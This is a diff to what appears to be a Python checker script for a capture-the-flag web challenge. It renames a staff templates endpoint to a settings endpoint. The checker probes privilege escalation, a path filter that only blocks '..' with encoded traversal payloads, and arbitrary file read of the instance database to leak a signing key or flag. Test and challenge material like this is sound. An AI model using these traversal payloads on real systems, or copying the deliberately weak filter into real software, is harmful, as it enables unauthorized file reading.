@@ -125,14 +125,14 @@ def main() -> int:
     print("== 权限边界")
     anon = Session(base)
     record(anon.get("/admin")[0] == 404, "GET /admin 不存在", "admin 页面残留")
-    record(anon.get("/staff/templates")[0] == 403, "未登录访问 /staff/templates 403")
+    record(anon.get("/staff/settings")[0] == 403, "未登录访问 /staff/settings 403")
 
     applicant, mailbox = new_applicant(base)
-    status, _ = applicant.post("/staff/templates", {"action": "save_source", "source_path": "/flag.txt"})
-    record(status == 403, "申请人保存模板来源被拒", "HTTP %d" % status)
+    status, _ = applicant.post("/staff/settings", {"action": "save_settings", "source_path": "/flag.txt"})
+    record(status == 403, "申请人保存模板文件路径被拒", "HTTP %d" % status)
 
     staff = become_staff(base)
-    record(staff.get("/staff/templates")[0] == 200, "越权拿到 Staff 模板页（第一段成立）")
+    record(staff.get("/staff/settings")[0] == 200, "越权拿到系统设置页（第一段成立）")
     status, _ = staff.post(
         "/tickets",
         {"title": "x", "amount_cents": "100", "equipment_list": "x", "public_note": ""},
@@ -146,33 +146,33 @@ def main() -> int:
 
     print("== 路径过滤（只拦 ..，绝对路径才是预期解法）")
     for raw in ("../flag.txt", "a/../../flag.txt", "....//flag.txt", "..%2fflag.txt"):
-        status, page = staff.post("/staff/templates", {"action": "save_source", "source_path": raw})
-        record("不允许包含" in page, "来源 %-16s 含 .. 被拒" % raw, "HTTP %d" % status)
+        status, page = staff.post("/staff/settings", {"action": "save_settings", "source_path": raw})
+        record("不允许包含" in page, "路径 %-16s 含 .. 被拒" % raw, "HTTP %d" % status)
 
     # 服务端真正看到的字符串是 URL 解码之后的：%2e%2e%2f -> ../
     status, page = staff.post_raw(
-        "/staff/templates", "action=save_source&source_path=%2e%2e%2fflag.txt"
+        "/staff/settings", "action=save_settings&source_path=%2e%2e%2fflag.txt"
     )
     record("不允许包含" in page, "URL 编码 ../ 解码后被拒", "HTTP %d" % status)
 
     status, page = staff.post_raw(
-        "/staff/templates", "action=save_source&source_path=%2e%2e%5cflag.txt"
+        "/staff/settings", "action=save_settings&source_path=%2e%2e%5cflag.txt"
     )
     record("不允许包含" in page, "URL 编码 ..\\ 解码后被拒", "HTTP %d" % status)
 
     # 双重编码：存下来只是字面文件名，没有穿越语义，读不到就回落
-    staff.post("/staff/templates", {"action": "save_source", "source_path": "%2e%2e/flag.txt"})
+    staff.post("/staff/settings", {"action": "save_settings", "source_path": "%2e%2e/flag.txt"})
     record(
-        "来源不可读" in staff.get("/staff/templates")[1],
+        "模板文件不可读" in staff.get("/staff/settings")[1],
         "双重编码 %252e 不构成穿越（回落内置模板）",
     )
-    staff.post("/staff/templates", {"action": "save_source", "source_path": ""})
+    staff.post("/staff/settings", {"action": "save_settings", "source_path": ""})
 
     print("== 读数据库能否拿到签名密钥 / Flag")
     if args.db:
-        staff.post("/staff/templates", {"action": "save_source", "source_path": args.db})
-        page = staff.get("/staff/templates")[1]
-        record("已读取来源" in page, "模板来源能读实例数据库（任意文件读取成立）")
+        staff.post("/staff/settings", {"action": "save_settings", "source_path": args.db})
+        page = staff.get("/staff/settings")[1]
+        record("已加载模板文件" in page, "模板文件路径能读实例数据库（任意文件读取成立）")
         submit(applicant)
         inbox = wait_mails(applicant, time.time() + args.wait)
         leaked = BODY_RE.search(inbox).group(1) if BODY_RE.search(inbox) else ""
